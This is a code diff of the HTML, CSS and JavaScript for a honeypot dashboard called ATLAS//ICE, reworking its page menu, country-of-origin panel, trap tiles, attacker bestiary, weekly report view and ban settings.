@@ -102,7 +102,8 @@ button[aria-pressed=true],button[aria-selected=true]{border-color:var(--accent);
 .logo b{color:var(--red);text-shadow:0 0 14px color-mix(in srgb,var(--red) 60%,#0000)}
 .logo span{color:var(--accent);text-shadow:0 0 14px color-mix(in srgb,var(--accent) 53%,#0000)}
 .status{display:flex;align-items:center;gap:8px;font-size:14px;color:var(--dim)}
-.dot{width:8px;height:8px;background:var(--yellow);box-shadow:0 0 10px var(--yellow);animation:bl 1.2s infinite}
+.dot{--c:var(--yellow);width:8px;height:8px;background:var(--c);box-shadow:0 0 10px var(--c);animation:bl 1.2s infinite}
+.dot.on{--c:var(--green)}.dot.lost{--c:var(--red)} /* yellow: still connecting, or a demo */
 @keyframes bl{50%{opacity:.25}}
 .me{display:flex;align-items:center;gap:var(--space-12);flex-wrap:wrap}
 .streak{display:flex;align-items:center;gap:var(--space-8);font-size:14px;color:var(--yellow)}
@@ -111,8 +112,28 @@ button[aria-pressed=true],button[aria-selected=true]{border-color:var(--accent);
 .chip .hex{width:36px;height:36px;font-size:17px}
 .chip .xpb{height:var(--meter-sm);background:var(--track);margin-top:3px;width:170px}
 .chip .xpb i,.lvl .xpb i{display:block;height:100%;background:var(--accent);box-shadow:0 0 10px var(--accent);transition:width .8s}
+/* the menu: the same block in every page (nav_test.go checks it) */
+header .wrap{padding-bottom:0}
+.decks{display:flex;flex-wrap:wrap;flex:1 0 100%;margin-left:-14px} /* the first word lines up with the logo */
+.decks a{display:inline-flex;align-items:center;justify-content:center;gap:4px;min-height:var(--control-md);padding:0 14px;font:700 14px/20px "Chakra Petch",sans-serif;color:var(--dim);text-decoration:none;transition:color .15s,background-color .15s}
+.decks a[hidden]{display:none}
+.decks a:hover{color:var(--ink);background:var(--tile)}
+.decks a[aria-current]{color:var(--accent);background:color-mix(in srgb,var(--accent) 10%,#0000);box-shadow:inset 0 -2px var(--accent)}
+@media(max-width:940px){.decks{margin-left:-10px}.decks a{padding:0 10px}.decks span{display:none}}
+@media(max-width:600px){.decks{margin:0}.decks a{flex:0 0 25%;min-height:44px;padding:0;font-size:13px}}
+@media(max-width:600px){header .wrap{position:relative}.me{width:100%}.me .set{position:absolute;top:8px;right:var(--space-16)}.me .chip{flex:1 0 100%}.chip .xpb{width:auto}.chip .xpb,.chip .hex~div{flex:1}}
+@media(max-width:374px){.brand .ver{display:none}}
+/* on a phone the page is long: a list of its parts, and long grids cut short until asked */
+.jump,.showall{display:none}
+@media(max-width:700px){
+  .jump{display:block;margin:12px auto 0!important}
+  .jump nav{display:grid;grid-template-columns:1fr 1fr;border:1px solid var(--line);border-top:0;background:var(--panel)}
+  .jump a{display:flex;align-items:center;min-height:44px;padding:0 var(--space-16);color:var(--ink);text-decoration:none;font-size:14px}
+  .short>:nth-child(n+9){display:none}
+  .short+.showall:not([hidden]){display:flex;width:100%;margin-top:12px}
+}
 .glitch{animation:gl 6s infinite}
-@keyframes gl{0%,92%,100%{transform:none}93%{transform:translate(2px,-1px);filter:hue-rotate(40deg)}95%{transform:translate(-2px,1px)}}
+@keyframes gl{0%,92%,100%{transform:none;filter:none}93%{transform:translate(2px,-1px);filter:hue-rotate(40deg)}95%{transform:translate(-2px,1px);filter:none}}
 </style>
 <header><div class="wrap">
   <div class="brand"><h1 class="logo glitch"><b>ATLAS</b><span>//ICE</span></h1>
@@ -128,18 +149,23 @@ button[aria-pressed=true],button[aria-selected=true]{border-color:var(--accent);
 ██╔╝██╔╝   ██║╚██████╗███████╗
 ╚═╝ ╚═╝    ╚═╝ ╚═════╝╚══════╝</span></pre><span class="ver" id="ver" hidden title="ATLAS//ICE version running on this server"></span></div>
   <div class="me">
-    <a class="navlink" href="charts">Signal deck</a>
-    <a class="navlink" id="cityLink" href="city">ICE City</a>
-    <a class="navlink" id="mdeck" href="machine.html" hidden>Machine deck</a>
-    <a class="navlink" id="pdeck" href="perimeter.html" hidden>Perimeter deck</a>
-    <a class="navlink" id="cdeck" href="cover.html" hidden>Cover deck</a>
-    <a class="navlink" id="labLink" href="lab" hidden>Lab</a>
-    <button type="button" class="set" id="setBtn" hidden aria-haspopup="dialog">Settings</button>
-    <div class="status"><i class="dot"></i><span id="stat">Connecting to node…</span></div>
+    <div class="status"><i class="dot" id="dot"></i><span id="stat">Connecting to node…</span></div>
     <div class="streak" id="streak" hidden><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M12 2c1 4 6 6 6 12a6 6 0 0 1-12 0c0-3 2-5 3-7 1 2 2 3 3 3 0-3-1-5 0-8z"/></svg><span></span></div>
     <div class="chip" id="chip" hidden><div class="hex" id="chipLv">1</div><div><div style="font-size:14px;display:flex;justify-content:space-between;gap:12px"><span id="chipRank"></span><span class="mono" id="chipXp" style="color:var(--dim);font-size:13px"></span></div><div class="xpb"><i id="chipBar" style="width:0"></i></div></div></div>
+    <button type="button" class="set" id="setBtn" hidden aria-haspopup="dialog">Settings</button>
   </div>
+  <nav class="decks" aria-label="Pages">
+    <a href="index.html" aria-current="page">Main<span>deck</span></a>
+    <a href="charts.html">Signal<span>deck</span></a>
+    <a id="cityLink" href="city.html">ICE City</a>
+    <a id="mdeck" href="machine.html" hidden>Machine<span>deck</span></a>
+    <a id="pdeck" href="perimeter.html" hidden>Perimeter<span>deck</span></a>
+    <a id="cdeck" href="cover.html" hidden>Cover<span>deck</span></a>
+    <a id="labLink" href="lab" hidden>Lab</a>
+    <a id="bdNav" href="braindance" hidden>Braindance</a>
+  </nav>
 </div></header>
+<details class="wrap fold jump" id="jump"><summary>On this page</summary><nav aria-label="On this page"></nav></details>
 
 <style>
 .hero{display:grid;grid-template-columns:minmax(0,1.55fr) minmax(0,1fr);gap:16px;padding-block:16px;align-items:stretch}
@@ -270,7 +296,15 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 
   <div class="box ctry">
     <div class="sub"><h2>Where they <em>come from</em></h2><span class="small">Where the attacking machines are. Often they are hacked themselves.</span></div>
-    <div id="ctry"></div>
+    <div id="ctry">
+      <p class="empty" id="cNone">No countries yet: they show up with the first attack.</p>
+      <div class="up" id="cUp" hidden>
+        <div id="cWays" role="group" aria-label="Countries, the busiest first"></div>
+        <div id="cChip"><canvas id="cArt" aria-hidden="true"></canvas>
+          <div id="cHud"><div class="co"><span id="cRank"></span><span id="cPos" aria-hidden="true"></span></div><div id="cLast"></div><div id="cName"></div><div id="cPc"></div><div id="cNum"></div></div></div>
+      </div>
+      <div class="okey" id="cKey" hidden><span class="g1"><i></i>Tarpit</span><span class="g2"><i></i>Decoy</span><span class="g3"><i></i>Ban</span></div>
+    </div>
   </div>
 </section>
 <section class="wrap" id="canBox" hidden style="padding-bottom:16px">
@@ -303,7 +337,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 <section class="wrap" id="trapBox" style="padding-bottom:16px">
   <div class="box">
     <div class="sub"><h2>Traps <em>armed</em></h2><span class="small">Each tile is a fake service that only attackers use. The big number counts the serious actions, the small one every contact. A busy tile is not a problem: nothing behind it is real.</span></div>
-    <div id="decoyBox" hidden><div class="dcg" id="decoys"></div><p class="dcoff" id="decoyOff" hidden></p></div>
+    <div id="decoyBox" hidden><div class="dcg short" id="decoys"></div><button type="button" class="showall"></button><p class="dcoff" id="decoyOff" hidden></p></div>
     <div class="stbar"><p class="kind">How far attackers got</p><div id="stages"></div></div>
   </div>
 </section>
@@ -317,10 +351,10 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 <section class="wrap" id="bestBox" hidden style="padding-bottom:16px">
   <div class="box">
     <div class="sub"><h2>Bestiary <em id="bestCount"></em></h2><span class="small">Attackers sorted by what they do, as a card collection. Just for fun.</span></div>
-    <div class="spg" id="speciesGrid"></div>
+    <div class="spg short" id="speciesGrid"></div><button type="button" class="showall"></button>
     <details class="fold sub-fold" data-fold="trophies"><summary>Trophy case <em>the best specimen of each species, kept for good</em></summary>
     <div class="troph" id="trophies"></div></details>
-    <p class="kind">Latest cards</p>
+    <div class="cardh"><p class="kind">Latest cards</p><button type="button" id="cardsL" aria-label="Previous cards">◀</button><button type="button" id="cardsR" aria-label="More cards">▶</button></div>
     <div class="cards" id="cards"></div>
   </div>
 </section>
@@ -384,7 +418,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
   <div class="box">
     <div class="sub"><h2>Weekly <em>reports</em></h2><span class="small">A summary of each week: what every trap caught and what attackers looked for. Contains attacker addresses, so only you see it.</span></div>
     <div class="tabs" id="repTabs"><span class="tabs" id="repList"></span><button type="button" id="repNow" aria-pressed="false">This week so far</button><button type="button" class="pri" id="repDl">Download .md</button></div>
-    <pre class="dterm" id="repView" style="max-height:480px;margin-top:12px" tabindex="0" aria-label="Weekly report"></pre>
+    <div class="rep" id="repView" tabindex="0" role="region" aria-label="Weekly report"></div>
   </div>
 </section>
 <section class="wrap">
@@ -441,7 +475,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 @media(max-width:820px){.row{grid-template-columns:minmax(0,1fr)}}
 .box{background:var(--panel);border:1px solid var(--line);padding:16px}
 .box h2{font-size:22px;margin-bottom:12px}
-.box h2 em{font-style:normal;color:var(--accent)}
+.box h2 em{flex:none;font-style:normal;color:var(--accent)}
 /* HUD header shared by every panel: the title sits in a solid bar, like the trap tiles */
 .box.box>h2,.box.box>.sub>h2{margin:-16px -16px 14px;height:var(--bar);padding:0 14px 0 12px;background:var(--accent);color:var(--on-accent);display:flex;flex-wrap:nowrap;align-items:center;gap:var(--space-4);position:relative;white-space:nowrap;overflow:hidden}
 .box.box>.sub{display:block;margin:0 0 14px}
@@ -450,7 +484,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .box.box>h2 em,.box.box>.sub h2 em{color:var(--on-accent)!important;text-shadow:none!important}
 .box.box>h2::before,.box.box>.sub h2::before{color:var(--on-accent)!important}
 .box.box>.sub .small,.box.box>.sub>span{display:block;font-size:13px}
-.box.box>h2::after,.box.box>.sub>h2::after{content:"";margin:0 -14px 0 auto;flex:none;width:142px;align-self:stretch;background:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 10 12'%3E%3Cpath d='M0 0L10 6L0 12z' fill='%2307060b'/%3E%3C/svg%3E") 2px 50%/10px 12px no-repeat,linear-gradient(90deg,var(--accent) 0 18px,#07060b 18px 22px,var(--accent) 22px 28px,#07060b 28px 32px,#0000 32px),repeating-linear-gradient(135deg,#07060b 0 8px,#0000 8px 16px)}
+.box.box>h2::after,.box.box>.sub>h2::after{content:"";margin:0 -14px 0 auto;flex:0 1 124px;min-width:0;align-self:stretch;background:linear-gradient(90deg,#07060b 0 4px,var(--accent) 4px 10px,#07060b 10px 14px,#0000 14px),repeating-linear-gradient(135deg,#07060b 0 8px,#0000 8px 16px)}
 .note:empty{display:none}
 /* panels with a HUD bar get a border in the bar colour, like the trap tiles */
 .box.box:has(>h2,>.sub),.rv.in .box.box:has(>h2,>.sub){border-color:var(--accent)}
@@ -458,11 +492,12 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .box.box>h2 [hidden]{display:none!important}
 
 .feed{height:300px;overflow:hidden;font-size:13px;display:flex;flex-direction:column;gap:3px}
+.feed:has(.empty){height:auto}.feed .empty{font-family:"Chakra Petch",sans-serif;margin:0}
 .feed div{flex:none;line-height:1.45;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;animation:in .4s}
 @keyframes in{from{opacity:0;transform:translateX(-8px)}}
-.flink{display:inline-flex;align-items:center;gap:8px;margin-left:12px;vertical-align:middle;font:600 12px/1 "JetBrains Mono",monospace;letter-spacing:.08em;text-transform:uppercase;color:var(--accent);text-decoration:none;text-shadow:none;padding:7px 10px 7px 12px;background:var(--tile);border:1px solid color-mix(in srgb,var(--accent) 35%,var(--line));transition:background .15s,border-color .15s,box-shadow .15s}
+.flink{flex:none;display:inline-flex;align-items:center;gap:8px;margin-left:12px;vertical-align:middle;font:600 12px/1 "JetBrains Mono",monospace;letter-spacing:.08em;text-transform:uppercase;color:var(--accent);text-decoration:none;text-shadow:none;padding:7px 10px 7px 12px;background:var(--tile);border:1px solid color-mix(in srgb,var(--accent) 35%,var(--line));transition:background .15s,border-color .15s,box-shadow .15s}
 .flink i{font-style:normal;transition:translate .15s}
-.flink:hover{background:color-mix(in srgb,var(--accent) 8%,#0000);border-color:var(--accent);box-shadow:0 0 14px color-mix(in srgb,var(--accent) 20%,#0000)}
+.flink:hover{background:color-mix(in srgb,var(--accent) 8%,var(--tile));border-color:var(--accent);box-shadow:0 0 14px color-mix(in srgb,var(--accent) 20%,#0000)}
 .flink:hover i{translate:3px 0}
 #logv{z-index:19}
 .sets fieldset{border:1px solid var(--line);margin:0 0 14px;padding:10px 14px 14px}
@@ -476,7 +511,12 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .sets .on{color:var(--green)}.sets .off{color:var(--dim)}
 .sets .help{font-size:13px;color:var(--dim);margin:6px 0 0}
 .sets .help a{color:var(--accent)}
-.sets input[type=checkbox]{width:18px;height:18px;accent-color:var(--accent)}
+.sets .st{font-size:13px}
+:is(.sets,.urlrow) input[type=checkbox]{appearance:none;-webkit-appearance:none;flex:none;display:grid;place-content:center;width:20px;height:20px;min-height:0;margin:0;padding:0;background:var(--well);border:1px solid var(--line-control);cursor:pointer}
+:is(.sets,.urlrow) input[type=checkbox]::before{content:"";width:12px;height:12px;background:var(--on-accent);clip-path:polygon(12% 46%,0 60%,38% 96%,100% 18%,86% 6%,37% 68%);scale:0}
+:is(.sets,.urlrow) input[type=checkbox]:checked{background:var(--accent);border-color:var(--accent)}:is(.sets,.urlrow) input[type=checkbox]:checked::before{scale:1}
+:is(.sets,.urlrow) input[type=checkbox]:hover:enabled{border-color:var(--accent)}:is(.sets,.urlrow) input[type=checkbox]:disabled{opacity:.45;cursor:not-allowed}
+@media(forced-colors:active){:is(.sets,.urlrow) input[type=checkbox]{appearance:auto;-webkit-appearance:auto}}
 .logbar{display:flex;flex-wrap:wrap;gap:8px;margin:12px 0}
 .logbar input,.logbar select{font:13px "JetBrains Mono",monospace;background:var(--well);color:var(--ink);border:1px solid var(--line-control);padding:8px 10px;min-height:var(--control-md)}
 .logbar input{flex:1 1 260px}
@@ -511,8 +551,35 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .panel.flash{animation:pflash 1.2s ease-out 1}
 @keyframes pflash{0%{border-color:var(--red);box-shadow:0 0 0 2px var(--red),0 0 48px color-mix(in srgb,var(--red) 60%,#0000)}100%{box-shadow:0 0 0 0 #0000}}
 .thead button{margin:0;min-height:0;clip-path:none;font:inherit;color:var(--accent);background:none;border:0;padding:0;cursor:pointer;text-decoration:underline dotted}
-#ctry>div{display:grid;grid-template-columns:7em minmax(0,1fr) 3em;align-items:center;gap:var(--space-8);margin-bottom:8px;font-size:15px}
-#ctry>div>span:last-child{text-align:end;color:var(--dim)}
+/* where they come from: the list, a cable from each country, and the chip that shows who hit last */
+#ctry{container-type:inline-size}
+#ctry .up{position:relative;display:grid;grid-template-columns:158px minmax(0,1fr);column-gap:clamp(34px,16cqi,92px);min-height:376px}
+#ctry .up>svg{position:absolute;inset:0;width:100%;height:100%;pointer-events:none;overflow:visible}
+#cWays{display:grid;grid-auto-rows:47px;align-content:start}
+#cWays button{all:unset;box-sizing:border-box;cursor:pointer;display:grid;grid-template-columns:minmax(0,1fr) auto;gap:4px 8px;align-content:center;font-size:15px;line-height:1.2;padding-left:8px;border-left:2px solid #0000}
+#cWays button:focus-visible{outline:2px solid var(--focus);outline-offset:-1px}
+#cWays .n{grid-column:1/-1;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}#cWays .q{font:13px/1 "JetBrains Mono",monospace;color:var(--dim);grid-column:2}
+#cWays .m{align-self:center;height:8px;background:var(--track);--m:repeating-linear-gradient(90deg,#000 0 4px,#0000 4px 6px);-webkit-mask:var(--m);mask:var(--m)}
+#cWays .m i{display:block;height:100%;background:var(--accent);opacity:.75;transition:width .5s}
+#cWays button:hover .n,#cWays [aria-pressed=true] :is(.n,.q){color:var(--accent)}#cWays [aria-pressed=true]{border-color:var(--accent)}#cWays [aria-pressed=true] .m i{opacity:1}
+#cWays .rest .n{color:var(--dim)}#cWays .rest .m{visibility:hidden}
+#ctry .wire{fill:none;stroke:var(--accent);opacity:.32;transition:opacity .4s}#ctry .wire.rest{stroke:var(--dim)}#ctry .wire.on{opacity:.85}
+#ctry .plug{fill:var(--accent);opacity:.6}#ctry .plug.rest{fill:var(--dim)}#ctry .plug.on{opacity:1}
+#ctry .pulse{fill:var(--c);filter:drop-shadow(0 0 4px var(--c)) drop-shadow(0 0 10px var(--c))}
+#ctry .g1{--c:var(--yellow)}#ctry .g2{--c:var(--violet)}#ctry .g3{--c:var(--red)}
+#cChip{position:relative;min-width:0;--k:16px;background:var(--accent);clip-path:polygon(0 0,calc(100% - var(--k)) 0,100% var(--k),100% 100%,var(--k) 100%,0 calc(100% - var(--k)))}
+#cChip::before{content:"";position:absolute;inset:2px;background:radial-gradient(75% 48% at 50% 40%,color-mix(in srgb,var(--c,var(--accent)) 19%,#0000),#0000 80%),var(--well);clip-path:polygon(0 0,calc(100% - var(--k) + 1px) 0,100% calc(var(--k) - 1px),100% 100%,calc(var(--k) - 1px) 100%,0 calc(100% - var(--k) + 1px))}
+#cChip.zap{animation:cZap .7s}@keyframes cZap{0%,20%{background:var(--c)}}
+#cArt{position:absolute;inset:0;width:100%;height:100%}
+#cHud{position:absolute;inset:14px 14px 16px 18px;display:flex;flex-direction:column;pointer-events:none}
+#cHud .co{font:12px/1.45 "JetBrains Mono",monospace;color:var(--dim);display:flex;flex-wrap:wrap;justify-content:space-between;column-gap:10px;padding-right:8px}
+#cLast{font:600 12px/1.45 "JetBrains Mono",monospace;color:var(--c,var(--dim));min-height:1.45em}
+#cName{margin:auto 0 0;font-size:21px;line-height:1.1;font-weight:700;text-wrap:balance;overflow-wrap:anywhere}
+#cPc{font:600 44px/1 "JetBrains Mono",monospace;color:var(--accent);letter-spacing:-.05em;margin:5px 0 4px;text-shadow:0 0 18px color-mix(in srgb,var(--accent) 50%,#0000)}
+#cNum{font-size:14px;color:var(--dim)}
+#ctry .okey{display:flex;flex-wrap:wrap;gap:4px 16px;margin:12px 0 0;font-size:13px;color:var(--dim)}#ctry .okey i{display:inline-block;width:9px;height:9px;margin-right:6px;background:var(--c)}
+@container(max-width:400px){#ctry .up{grid-template-columns:126px minmax(0,1fr);min-height:384px}#cWays{grid-auto-rows:48px}#cWays button{padding-left:6px;column-gap:6px}#cWays .q{font-size:12px}#cHud{inset:12px 8px 14px 12px}#cName{font-size:17px}#cPc{font-size:31px}#cHud .co,#cLast{font-size:11px}}
+@media(min-width:821px){#nowRow .feed{height:404px}}
 </style>
 
 <style>
@@ -570,6 +637,13 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .card .pw{color:var(--yellow)}
 .empty{font-size:14px;color:var(--dim);padding:8px 0}
 .empty::before{content:"[ NO SIGNAL ] ";font:12px "JetBrains Mono",monospace;color:var(--dim)}
+.cards.r{mask-image:linear-gradient(90deg,#000 calc(100% - 64px),#0000)}.cards.l{mask-image:linear-gradient(270deg,#000 calc(100% - 64px),#0000)}.cards.l.r{mask-image:linear-gradient(90deg,#0000,#000 64px calc(100% - 64px),#0000)}
+.cardh{display:flex;align-items:center;gap:8px;margin-bottom:8px}.cardh .kind{margin:0 auto 0 0}.cardh button{width:var(--control-md);padding:0}
+.rep{max-height:560px;overflow:auto;margin-top:12px;padding:4px 16px 16px;background:var(--well);border:1px solid var(--line);font-size:15px;color:var(--dim)}
+.rep h3{margin:12px 0 4px;font-size:20px;color:var(--ink)}.rep h4{margin:24px 0 8px;font-size:17px;color:var(--accent)}.rep p{margin:0 0 8px;max-width:75ch}.rep ul{margin:0 0 8px;padding-left:20px}.rep li{overflow-wrap:anywhere}
+.rep .tw{overflow-x:auto;margin-bottom:12px;background:linear-gradient(90deg,var(--well) 40%,#0000) 0 0/40px 100% no-repeat local,linear-gradient(270deg,var(--well) 40%,#0000) 100% 0/40px 100% no-repeat local,linear-gradient(90deg,color-mix(in srgb,var(--accent) 35%,#0000),#0000) 0 0/16px 100% no-repeat scroll,linear-gradient(270deg,color-mix(in srgb,var(--accent) 35%,#0000),#0000) 100% 0/16px 100% no-repeat scroll}.rep table{border-collapse:collapse;width:100%}.rep th{font-size:13px;font-weight:600;color:var(--dim);white-space:nowrap}.rep td{color:var(--ink)}
+.rep :is(th,td){padding:6px 14px 6px 0;text-align:left;vertical-align:top;border-bottom:1px solid var(--line)}.rep .n{text-align:right;white-space:nowrap;font-variant-numeric:tabular-nums}.rep :is(th,td):last-child{padding-right:0}
+.rep code{font:13px/20px "JetBrains Mono",monospace;color:var(--code);overflow-wrap:anywhere}.rep td:first-child{min-width:130px}@media(max-width:700px){.rep{padding:4px 12px 12px;font-size:14px}.rep :is(th,td){padding-right:8px}.rep th{white-space:normal}.rep td:first-child{min-width:84px}}.rep td b{margin-left:4px;padding:0 6px;font-size:13px;color:var(--on-accent);background:var(--yellow)}
 .troph{display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,270px),1fr));gap:12px;margin-bottom:18px}
 .troph .card{flex:none}
 .card .won{font-size:13px;color:var(--dim)}
@@ -598,7 +672,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .fam .tr code{display:block;font:12px "JetBrains Mono",monospace;color:var(--code);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
 .fam .tr span:last-child{color:var(--dim);font:12px "JetBrains Mono",monospace}
 .tchips{display:flex;flex-wrap:wrap;gap:var(--space-8)}
-.urlrow{display:flex;gap:10px;align-items:flex-start;padding:8px 0;border-top:1px solid var(--line);cursor:pointer}.urlrow input{width:18px;height:18px;min-height:0;margin:2px 0 0;flex:none;accent-color:var(--accent)}.urlrow>span{min-width:0}.urlrow code{display:block;overflow-wrap:anywhere;margin-bottom:4px}.urlrow small{display:block;margin-top:4px;font-size:13px;color:var(--dim)}
+.urlrow{display:flex;gap:10px;align-items:flex-start;padding:8px 0;border-top:1px solid var(--line);cursor:pointer}.urlrow input{translate:0 1px}.urlrow>span{min-width:0}.urlrow code{display:block;overflow-wrap:anywhere;margin-bottom:4px}.urlrow small{display:block;margin-top:4px;font-size:13px;color:var(--dim)}
 .tchip{font:12px "JetBrains Mono",monospace;--r:initial;padding:2px 8px;border:1px solid var(--r,var(--line-control));color:var(--ink);background:var(--panel);margin:0;min-height:0;clip-path:none}
 button.tchip{cursor:pointer}
 button.tchip:hover,button.tchip:focus-visible{background:var(--track)}
@@ -679,9 +753,10 @@ body.boss>header,body.boss>section,body.boss>details{animation:hit .5s}
 #boot.grid{background:linear-gradient(color-mix(in srgb,var(--accent) 13%,#0000) 1px,#0000 1px) 0 0/100% 36px,linear-gradient(90deg,color-mix(in srgb,var(--accent) 13%,#0000) 1px,#0000 1px) 0 0/36px 100%,var(--well)}
 @media (prefers-reduced-motion:reduce){#sweep{display:none}}
 @keyframes hit{20%{transform:translate(4px,-2px);filter:hue-rotate(90deg)}40%{transform:translate(-4px,2px)}60%{transform:translate(2px,1px);filter:hue-rotate(-60deg)}}
-body.crt{filter:contrast(1.08) saturate(1.2)}
+/* effects: unlocked with the levels, worn by every deck; keep the block the same on each page */
+/* on the root: a filter on the body would unpin everything fixed */
+html:has(body.crt){filter:contrast(1.08) saturate(1.2)}
 body.crt::before{content:"";position:fixed;inset:0;pointer-events:none;z-index:8;border-radius:32px;box-shadow:inset 0 0 140px #000,inset 0 0 0 6px #000;background:radial-gradient(ellipse at center,#0000 62%,#0008 100%)}
-/* unlocks from level 11: scanlines, frost, bloom, a pulsing grid, digital rain, a chromatic split on bans */
 body.fx-scan::after{content:"";position:fixed;inset:0;pointer-events:none;z-index:9;background:repeating-linear-gradient(#0000 0 2px,#0000002e 2px 3px)}
 body.fx-frost .box{box-shadow:inset 0 0 0 1px #cfeaff33,inset 0 0 24px #cfeaff1c}
 body.fx-bloom .k>div,body.fx-bloom .big{text-shadow:0 0 12px currentColor,0 0 28px currentColor}
@@ -689,8 +764,10 @@ body.fx-bloom .k>div,body.fx-bloom .big{text-shadow:0 0 12px currentColor,0 0 28
   background:linear-gradient(var(--accent) 1px,#0000 1px) 0 0/48px 48px,linear-gradient(90deg,var(--accent) 1px,#0000 1px) 0 0/48px 48px}
 @keyframes gridp{50%{opacity:.09}}
 #fxrain{position:fixed;inset:0;width:100%;height:100%;pointer-events:none;z-index:7;opacity:.09}
-body.hit-split .k>div,body.hit-split .box h2,body.hit-split .logo{animation:ngl .3s steps(3)}
 @media (prefers-reduced-motion:reduce){#fxgrid{animation:none}}
+/* end effects */
+/* a chromatic split on bans */
+body.hit-split .k>div,body.hit-split .box h2,body.hit-split .logo{animation:ngl .3s steps(3)}
 </style>
 <div id="toast" aria-live="polite"></div>
 <style>
@@ -741,10 +818,14 @@ textarea{width:100%;height:120px;background:var(--well);color:var(--ink);border:
 .dtl time{font:12px "JetBrains Mono",monospace;color:var(--dim);white-space:nowrap}
 .dterm{border:1px solid var(--line);font:13px/20px "JetBrains Mono",monospace;background:var(--well);color:var(--code);padding:10px;max-height:300px;overflow:auto;white-space:pre-wrap;overflow-wrap:anywhere;margin:0}
 .dterm .pw{color:var(--yellow)}
+.dreal{margin:12px 0;border:1px solid var(--line);border-left:3px solid var(--accent);background:var(--tile);padding:12px}.dreal.hot{border-left-color:var(--amber)}
+.dreal h4{margin:0}.dreal .dhelp{font-size:14px;color:var(--ink)}
 .dabuse{margin-top:12px;border:1px solid var(--line);background:var(--tile);padding:12px}
 .dabuse p{margin:6px 0;font-size:14px}
 .dabuse .cm{font:13px "JetBrains Mono",monospace;color:var(--code);background:var(--well);padding:8px 10px}
 .dabuse .rhead{margin:12px 0 2px;font:600 12px "JetBrains Mono",monospace;letter-spacing:.08em;text-transform:uppercase;color:var(--accent)}
+.dabuse .rhead a{margin-left:8px;font-weight:400;letter-spacing:0;text-transform:none;color:var(--dim);text-decoration:underline;text-underline-offset:2px}
+.dabuse .rhead a:hover,.dabuse .rhead a:focus-visible{color:var(--accent)}
 .dacts{display:flex;flex-wrap:wrap;gap:8px;margin-top:10px}
 /* fields in the theme: square, dark, cyan chevron and glow (dossier ban row, settings, log filters) */
 .dacts select,.dacts input,.sets select,.logbar select,.logbar input{appearance:none;-webkit-appearance:none;border-radius:0;font:13px "JetBrains Mono",monospace;background-color:var(--well);color:var(--ink);border:1px solid var(--line-control);padding:8px 10px;min-height:var(--control-md);box-sizing:border-box;transition:border-color .15s,box-shadow .15s}
@@ -804,7 +885,7 @@ option{background:var(--tile);color:var(--ink)}
   .dos{position:static;padding:0;overflow:visible}.dos::before{display:none}.dosIn{max-height:none;overflow:visible}
   .dosIn{box-shadow:none;border:1px solid #000;background:#fff;color:#000}
   .dosIn *{color:#000!important;background:#fff!important;border-color:#999!important;max-height:none!important}
-  .dosIn .x,.dacts,.more{display:none!important}
+  .dosIn .x,.dacts,.more,.noprint{display:none!important}
   .oRest[hidden]{display:inline!important}
 }
 </style>
@@ -830,7 +911,7 @@ option{background:var(--tile);color:var(--ink)}
   <fieldset><legend>Bans</legend>
     <p class="help" style="margin-top:0">A ban blocks an address on every port of this server. The defaults are fine for most servers. Do add your own address under <b>Never ban</b>, so you cannot lock yourself out.</p>
     <div class="row2"><label for="s_BAN_AFTER_CMDS">Ban after this many commands in the fake shell</label><input type="number" min="1" max="100" id="s_BAN_AFTER_CMDS" data-k="BAN_AFTER_CMDS">
-    <label for="s_SHELL_ADMIT_AFTER">Let a bot in at this login attempt</label><input type="number" min="1" max="20" id="s_SHELL_ADMIT_AFTER" data-k="SHELL_ADMIT_AFTER">
+    <label for="s_SHELL_ADMIT_AFTER">Let a bot in at this login attempt (0 = only with a password from its list)</label><input type="number" min="0" max="20" id="s_SHELL_ADMIT_AFTER" data-k="SHELL_ADMIT_AFTER">
     <label for="s_SHELL_PASSWORD_REALISM">After a bot changes the password, accept only the new one</label><input type="checkbox" id="s_SHELL_PASSWORD_REALISM" data-k="SHELL_PASSWORD_REALISM">
     <label for="s_BAN_ON_SESSION_END">Ban when a visit to the fake shell ends</label><input type="checkbox" id="s_BAN_ON_SESSION_END" data-k="BAN_ON_SESSION_END">
     <label for="s_HUMAN_BAN">Ban real people at once (off: let them play, so you can watch)</label><input type="checkbox" id="s_HUMAN_BAN" data-k="HUMAN_BAN">
@@ -907,6 +988,10 @@ option{background:var(--tile);color:var(--ink)}
 <script>
 {
 const $=id=>document.getElementById(id);
+const stat=(t,on)=>{$('stat').textContent=t;$('dot').className=on?'dot on':'dot'};
+const decks=(own,brain)=>{ // the menu: own pages only for the owner, the last ones only with a brain behind
+  $('mdeck').hidden=$('pdeck').hidden=$('cdeck').hidden=!own;$('labLink').hidden=$('bdNav').hidden=!(own&&brain);$('cityLink').hidden=!brain};
+decks(!location.pathname.includes('/public/')&&location.hash!=='#public',location.protocol!=='file:');
 // Enter in a field must not reload the page (the CSP allows no onsubmit="")
 for(const id of ['setForm','logForm'])$(id).addEventListener('submit',e=>e.preventDefault());
 const esc=s=>String(s??'').replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
@@ -1169,7 +1254,7 @@ const initReveal=()=>{
   addEventListener('scroll',()=>{if(pend)return;pend=true;requestAnimationFrame(()=>{pend=false;
     document.querySelectorAll('.rv:not(.in)').forEach(el=>{const r=el.getBoundingClientRect();if(r.height&&r.bottom<0){offSeen(el);el.classList.add('in')}})})},{passive:true});
 };
-const CALM={now:'no bots in the tarpit right now',time:'no time wasted yet',bans:'no bans yet',ai:'nobody in the fake shell yet',community:'no community reports yet'};
